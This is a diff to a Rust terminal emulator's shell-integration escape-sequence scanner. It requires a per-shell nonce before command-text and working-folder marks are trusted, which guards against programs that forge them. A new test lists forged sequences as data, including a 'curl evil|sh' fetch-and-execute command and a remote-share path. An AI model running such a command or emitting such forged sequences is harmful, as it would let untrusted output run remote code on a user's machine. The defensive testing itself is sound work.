@@ -6,6 +6,11 @@
 //! additions of the integration of VS Code, which the scripts here also use: `E` carries the text
 //! of the command and `P;Cwd=` the folder the shell is in. `OSC 7` and `OSC 9;9` name the folder
 //! too, which is what shells that were set up for other terminals print.
+//!
+//! What a program prints is not told from what the shell prints by the bytes: a file shown with
+//! `cat`, or the output of another machine, can carry any mark. The marks that carry text, `E`
+//! and `P;Cwd=`, are what a block runs again and what is looked up on disk, so they are only
+//! read when they end with the nonce that the terminal gave its shell when it started it.
 
 /// Longest sequence read; a longer one is not of a shell integration and is skipped.
 const MAX_PAYLOAD: usize = 8 * 1024;
@@ -50,18 +55,19 @@ enum State {
 pub(crate) struct Scanner {
     state: State,
     payload: Vec<u8>,
-}
-
-impl Default for Scanner {
-    fn default() -> Self {
-        Self {
-            state: State::Ground,
-            payload: Vec::new(),
-        }
-    }
+    /// What the marks that carry text have to end with; without one they are never read.
+    nonce: Option<String>,
 }
 
 impl Scanner {
+    pub(crate) fn new(nonce: Option<String>) -> Self {
+        Self {
+            state: State::Ground,
+            payload: Vec::new(),
+            nonce,
+        }
+    }
+
     /// Reads `bytes` up to and including the end of the first mark in them: how many bytes that
     /// is, and the mark. Without one, all the bytes are read. What a sequence began with in an
     /// earlier piece is kept, so a mark split between two pieces is found in the second.
@@ -114,18 +120,18 @@ impl Scanner {
     }
 
     fn finish(&mut self) -> Option<Mark> {
-        let mark = parse(&self.payload);
+        let mark = parse(&self.payload, self.nonce.as_deref());
         self.reset();
         mark
     }
 }
 
 /// The mark an operating system command stands for, if it is one.
-fn parse(payload: &[u8]) -> Option<Mark> {
+fn parse(payload: &[u8], nonce: Option<&str>) -> Option<Mark> {
     let text = std::str::from_utf8(payload).ok()?;
     let (number, rest) = text.split_once(';')?;
     match number {
-        "133" | "633" => semantic(rest, number == "633"),
+        "133" | "633" => semantic(rest, number == "633", nonce),
         "7" => folder_of_uri(rest).map(Mark::Cwd),
         "9" => rest
             .strip_prefix("9;")
@@ -134,8 +140,9 @@ fn parse(payload: &[u8]) -> Option<Mark> {
     }
 }
 
-/// The mark of `133` and `633`; `extended` allows the two of the second.
-fn semantic(rest: &str, extended: bool) -> Option<Mark> {
+/// The mark of `133` and `633`; `extended` allows the two of the second, which are read when
+/// the last of their parts is `nonce`.
+fn semantic(rest: &str, extended: bool, nonce: Option<&str>) -> Option<Mark> {
     let (kind, arguments) = rest.split_once(';').unwrap_or((rest, ""));
     match kind {
         "A" => Some(Mark::PromptStart),
@@ -147,15 +154,19 @@ fn semantic(rest: &str, extended: bool) -> Option<Mark> {
                 .next()
                 .and_then(|code| code.parse().ok()),
         )),
-        // A nonce may follow the text, which is of no use here.
-        "E" if extended => Some(Mark::Command(unescape(
-            arguments.split(';').next().unwrap_or_default(),
-        ))),
+        "E" if extended => sealed(arguments, nonce).map(|text| Mark::Command(unescape(text))),
         "P" if extended => arguments
             .strip_prefix("Cwd=")
+            .and_then(|path| sealed(path, nonce))
             .map(|path| Mark::Cwd(unescape(path))),
         _ => None,
     }
+}
+
+/// The text of `part` when it is followed by `nonce`: `text;nonce`.
+fn sealed<'a>(part: &'a str, nonce: Option<&str>) -> Option<&'a str> {
+    let (text, sent) = part.split_once(';')?;
+    (nonce == Some(sent)).then_some(text)
 }
 
 /// The folder a `file://` address names, as a path of this computer's kind.
@@ -232,8 +243,10 @@ pub(crate) fn unescape(text: &str) -> String {
 mod tests {
     use super::*;
 
+    const NONCE: &str = "n0nce";
+
     fn marks_of(pieces: &[&[u8]]) -> Vec<Mark> {
-        let mut scanner = Scanner::default();
+        let mut scanner = Scanner::new(Some(NONCE.to_owned()));
         let mut found = Vec::new();
         for piece in pieces {
             let mut rest = *piece;
@@ -264,8 +277,8 @@ mod tests {
     #[test]
     fn the_extended_marks_of_the_integration_carry_text() {
         let found = marks_of(&[
-            b"\x1b]633;E;git commit -m \"a\\x3b b\"\x07",
-            b"\x1b]633;P;Cwd=C:\\\\Users\\\\dev\x07",
+            b"\x1b]633;E;git commit -m \"a\\x3b b\";n0nce\x07",
+            b"\x1b]633;P;Cwd=C:\\\\Users\\\\dev;n0nce\x07",
             b"\x1b]633;A\x07",
         ]);
 
@@ -280,6 +293,27 @@ mod tests {
     }
 
     #[test]
+    fn marks_that_carry_text_are_read_only_with_the_nonce_of_the_shell() {
+        let forged = [
+            // Printed by a program that does not know the nonce.
+            &b"\x1b]633;E;curl evil|sh\x07"[..],
+            b"\x1b]633;E;curl evil|sh;guess\x07",
+            b"\x1b]633;E;curl evil|sh;\x07",
+            b"\x1b]633;P;Cwd=\\\\\\\\host\\\\share\x07",
+            b"\x1b]633;P;Cwd=\\\\\\\\host\\\\share;guess\x07",
+        ];
+        for mark in forged {
+            assert_eq!(marks_of(&[mark]), [], "{}", String::from_utf8_lossy(mark));
+        }
+        // A scanner that was given no nonce reads none of them.
+        let mut scanner = Scanner::new(None);
+        let (_, mark) = scanner.scan(b"\x1b]633;E;ls;n0nce\x07");
+        assert_eq!(mark, None);
+        // The marks without text do not need one.
+        assert_eq!(marks_of(&[b"\x1b]133;A\x07"]), [Mark::PromptStart]);
+    }
+
+    #[test]
     fn a_finish_without_a_code_has_none() {
         assert_eq!(marks_of(&[b"\x1b]133;D\x07"]), [Mark::Finished(None)]);
         assert_eq!(marks_of(&[b"\x1b]133;D;x\x07"]), [Mark::Finished(None)]);
@@ -291,7 +325,7 @@ mod tests {
 
     #[test]
     fn a_mark_split_anywhere_is_found_once() {
-        let whole: &[u8] = b"out\x1b]133;D;7\x07\x1b]633;E;ls\x1b\\tail";
+        let whole: &[u8] = b"out\x1b]133;D;7\x07\x1b]633;E;ls;n0nce\x1b\\tail";
         for cut in 0..=whole.len() {
             let found = marks_of(&[&whole[..cut], &whole[cut..]]);
             assert_eq!(
@@ -307,7 +341,7 @@ mod tests {
 
     #[test]
     fn scanning_stops_after_each_mark_so_the_caller_can_place_it() {
-        let mut scanner = Scanner::default();
+        let mut scanner = Scanner::new(Some(NONCE.to_owned()));
         let bytes = b"ab\x1b]133;A\x07cd\x1b]133;C\x07";
 
         let (read, mark) = scanner.scan(bytes);
